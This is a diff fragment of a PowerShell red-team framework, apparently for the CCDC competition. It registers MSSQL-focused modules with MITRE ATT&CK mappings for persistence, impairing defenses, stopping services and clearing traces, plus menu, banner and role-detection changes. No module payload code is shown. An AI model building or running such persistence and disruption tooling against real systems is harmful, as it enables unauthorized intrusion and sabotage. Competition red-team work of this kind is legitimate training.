+    } catch {}
+
+    Write-Success "MssqlShift complete"
+}
+
+# =============================================================================
 # MODULE METADATA
 # =============================================================================
 
@@ -1493,6 +2152,12 @@ $_ModuleOrder = @(
     'ShimSham',
     'BoneYard',
     'SIPProvider',
+    'SqlPoison',
+    'SqlConfig',
+    'SqlAgent',
+    'PortFence',
+    'SvcSmash',
+    'MssqlShift',
     'GraveyardShift'
 )
 
@@ -1504,6 +2169,12 @@ $_RoleFilter = @{
     'ShimSham'       = $null
     'BoneYard'       = 'IsAD'
     'SIPProvider'    = $null
+    'SqlPoison'      = 'IsMSSQL'
+    'SqlConfig'      = 'IsMSSQL'
+    'SqlAgent'       = 'IsMSSQL'
+    'PortFence'      = 'IsMSSQL'
+    'SvcSmash'       = 'IsMSSQL'
+    'MssqlShift'     = 'IsMSSQL'
     'GraveyardShift' = $null
 }
 
@@ -1515,6 +2186,12 @@ $_ModuleMitre = @{
     'ShimSham'       = 'T1546.011'
     'BoneYard'       = 'T1078.002/T1098'
     'SIPProvider'    = 'T1553.003/T1553.004'
+    'SqlPoison'      = 'T1098.001/T1505.001'
+    'SqlConfig'      = 'T1562'
+    'SqlAgent'       = 'T1053.002'
+    'PortFence'      = 'T1562.004'
+    'SvcSmash'       = 'T1489/T1562.004'
+    'MssqlShift'     = 'T1070'
     'GraveyardShift' = 'T1070'
 }
 
@@ -1526,18 +2203,30 @@ $_ModuleRole = @{
     'ShimSham'       = 'All'
     'BoneYard'       = 'DC only'
     'SIPProvider'    = 'All'
+    'SqlPoison'      = 'MSSQL only'
+    'SqlConfig'      = 'MSSQL only'
+    'SqlAgent'       = 'MSSQL only'
+    'PortFence'      = 'MSSQL only'
+    'SvcSmash'       = 'MSSQL only'
+    'MssqlShift'     = 'MSSQL only'
     'GraveyardShift' = 'All (LAST)'
 }
 
 $_nameAliases = @{
-    '1' = 'GhostThread';    'ghostthread' = 'GhostThread';    'ghost' = 'GhostThread';    'corprofiler' = 'GhostThread'
-    '2' = 'ActiveSetup';    'activesetup' = 'ActiveSetup';    'active' = 'ActiveSetup';   'setup' = 'ActiveSetup'
-    '3' = 'PrintProcessor'; 'printprocessor' = 'PrintProcessor'; 'print' = 'PrintProcessor'; 'pp' = 'PrintProcessor'
-    '4' = 'NetshHook';      'netshhook' = 'NetshHook';        'netsh' = 'NetshHook';      'hook' = 'NetshHook'
-    '5' = 'ShimSham';       'shimsham' = 'ShimSham';          'shim' = 'ShimSham';        'sdb' = 'ShimSham'
-    '6' = 'BoneYard';       'boneyard' = 'BoneYard';          'bone' = 'BoneYard';        'dsrm' = 'BoneYard';        'ad' = 'BoneYard'
-    '7' = 'SIPProvider';    'sipprovider' = 'SIPProvider';    'sip' = 'SIPProvider';      'trust' = 'SIPProvider';    'cert' = 'SIPProvider'
-    '8' = 'GraveyardShift'; 'graveyardshift' = 'GraveyardShift'; 'graveyard' = 'GraveyardShift'; 'cleanup' = 'GraveyardShift'
+    '1'  = 'GhostThread';    'ghostthread'    = 'GhostThread';    'ghost'    = 'GhostThread';    'corprofiler' = 'GhostThread'
+    '2'  = 'ActiveSetup';    'activesetup'    = 'ActiveSetup';    'active'   = 'ActiveSetup';    'setup'       = 'ActiveSetup'
+    '3'  = 'PrintProcessor'; 'printprocessor' = 'PrintProcessor'; 'print'    = 'PrintProcessor'; 'pp'          = 'PrintProcessor'
+    '4'  = 'NetshHook';      'netshhook'      = 'NetshHook';      'netsh'    = 'NetshHook';      'hook'        = 'NetshHook'
+    '5'  = 'ShimSham';       'shimsham'       = 'ShimSham';       'shim'     = 'ShimSham';       'sdb'         = 'ShimSham'
+    '6'  = 'BoneYard';       'boneyard'       = 'BoneYard';       'bone'     = 'BoneYard';       'dsrm'        = 'BoneYard';       'ad'      = 'BoneYard'
+    '7'  = 'SIPProvider';    'sipprovider'    = 'SIPProvider';    'sip'      = 'SIPProvider';    'trust'       = 'SIPProvider';    'cert'    = 'SIPProvider'
+    '8'  = 'SqlPoison';      'sqlpoison'      = 'SqlPoison';      'poison'   = 'SqlPoison';      'sql'         = 'SqlPoison'
+    '9'  = 'SqlConfig';      'sqlconfig'      = 'SqlConfig';      'config'   = 'SqlConfig';      'port'        = 'SqlConfig'
+    '10' = 'SqlAgent';       'sqlagent'       = 'SqlAgent';       'agent'    = 'SqlAgent';       'job'         = 'SqlAgent'
+    '11' = 'PortFence';      'portfence'      = 'PortFence';      'fence'    = 'PortFence';      'fw'          = 'PortFence'
+    '12' = 'SvcSmash';       'svcsmash'       = 'SvcSmash';       'smash'    = 'SvcSmash';       'rdp'         = 'SvcSmash'
+    '13' = 'MssqlShift';     'mssqlshift'     = 'MssqlShift';     'mshift'   = 'MssqlShift'
+    '14' = 'GraveyardShift'; 'graveyardshift' = 'GraveyardShift'; 'graveyard'= 'GraveyardShift'; 'cleanup'     = 'GraveyardShift'
 }
 
 # =============================================================================
@@ -1558,7 +2247,8 @@ function Get-RoleAvailable {
     param([string]$ModName)
     $roleVar = $_RoleFilter[$ModName]
     if (-not $roleVar) { return $true }
-    if ($roleVar -eq 'IsAD') { return $script:IsAD }
+    if ($roleVar -eq 'IsAD')    { return $script:IsAD    }
+    if ($roleVar -eq 'IsMSSQL') { return $script:IsMSSQL }
     return $true
 }
 
@@ -1592,9 +2282,10 @@ function Show-Menu {
     $state = Read-StateFile
     Write-Host ""
     Write-Host "╔══════════════════════════════════════════════════════════════════════╗" -ForegroundColor Magenta
-    Write-Host ("║  CCDC P5 COMBINED  |  AD:{0,-5}  MSSQL:{1,-5}  r77:N/A              ║" -f `
-        $(if ($script:IsAD) { 'YES ' } else { 'NO  ' }),
-        $(if ($script:IsMSSQL) { 'YES ' } else { 'NO  ' })) -ForegroundColor Magenta
+    Write-Host ("║  CCDC P5 COMBINED  |  AD:{0,-5}  MSSQL:{1,-5}  Agent:{2,-5}  14 mods  ║" -f `
+        $(if ($script:IsAD)       { 'YES ' } else { 'NO  ' }),
+        $(if ($script:IsMSSQL)    { 'YES ' } else { 'NO  ' }),
+        $(if ($script:IsSQLAgent) { 'YES ' } else { 'NO  ' })) -ForegroundColor Magenta
     Write-Host "╠═══╦══════════════════╦═════════════════════╦══════════╦═════════════╣" -ForegroundColor Magenta
     Write-Host "║ # ║ Module           ║ MITRE               ║ Role     ║ Status      ║" -ForegroundColor Magenta
     Write-Host "╠═══╬══════════════════╬═════════════════════╬══════════╬═════════════╣" -ForegroundColor Magenta
@@ -1688,6 +2379,12 @@ function Run-Modules {
                 'ShimSham'       { Invoke-ShimSham       }
                 'BoneYard'       { Invoke-BoneYard       }
                 'SIPProvider'    { Invoke-SIPProvider    }
+                'SqlPoison'      { Invoke-SqlPoison      }
+                'SqlConfig'      { Invoke-SqlConfig      }
+                'SqlAgent'       { Invoke-SqlAgent       }
+                'PortFence'      { Invoke-PortFence      }
+                'SvcSmash'       { Invoke-SvcSmash       }
+                'MssqlShift'     { Invoke-MssqlShift     }
                 'GraveyardShift' { Invoke-GraveyardShift }
             }
         } catch {
@@ -1728,8 +2425,10 @@ function Run-Modules {
 # ROLE DETECTION
 # =============================================================================
 
-$script:IsAD    = $null -ne (Get-Service -Name 'NTDS'        -ErrorAction SilentlyContinue)
-$script:IsMSSQL = $null -ne (Get-Service -Name 'MSSQLSERVER' -ErrorAction SilentlyContinue)
+$script:IsAD       = $null -ne (Get-Service -Name 'NTDS'           -ErrorAction SilentlyContinue)
+$script:IsMSSQL    = $null -ne (Get-Service -Name 'MSSQLSERVER'    -ErrorAction SilentlyContinue)
+$script:IsSQLAgent = $null -ne (Get-Service -Name 'SQLSERVERAGENT' -ErrorAction SilentlyContinue) -and
+                     (Get-Service -Name 'SQLSERVERAGENT' -ErrorAction SilentlyContinue).Status -eq 'Running'
 
 # =============================================================================
 # BANNER
@@ -1738,10 +2437,11 @@ $script:IsMSSQL = $null -ne (Get-Service -Name 'MSSQLSERVER' -ErrorAction Silent
 function Show-Banner {
     Write-Host ""
     Write-Host " ///////////////////////////////\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\" -ForegroundColor Red
-    Write-Host "   CCDC WINDOWS -- PHASE 5 COMBINED PERSISTENCE" -ForegroundColor Red
+    Write-Host "   CCDC WINDOWS -- PHASE 5 COMBINED (14 MODULES)" -ForegroundColor Red
     Write-Host "   GhostThread . ActiveSetup . PrintProcessor . NetshHook" -ForegroundColor DarkRed
     Write-Host "   ShimSham . BoneYard . SIPProvider . GraveyardShift" -ForegroundColor DarkRed
-    Write-Host "   8 modules -- persistence vectors NOT covered by P1-P4" -ForegroundColor DarkYellow
+    Write-Host "   SqlPoison . SqlConfig . SqlAgent . PortFence . SvcSmash . MssqlShift" -ForegroundColor DarkRed
+    Write-Host "   P1-P4 gaps (all boxes) + MSSQL disruption (MSSQL box only)" -ForegroundColor DarkYellow
     Write-Host " \\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\///////////////////////////////  " -ForegroundColor Red
     Write-Host ""
 }
@@ -1751,7 +2451,7 @@ function Show-Banner {
 # =============================================================================
 
 Show-Banner
-Write-Info "Detected roles: AD=$($script:IsAD)  MSSQL=$($script:IsMSSQL)"
+Write-Info "Detected roles: AD=$($script:IsAD)  MSSQL=$($script:IsMSSQL)  SQLAgent=$($script:IsSQLAgent)"
 Write-Host ""
 
 if ($Status) {
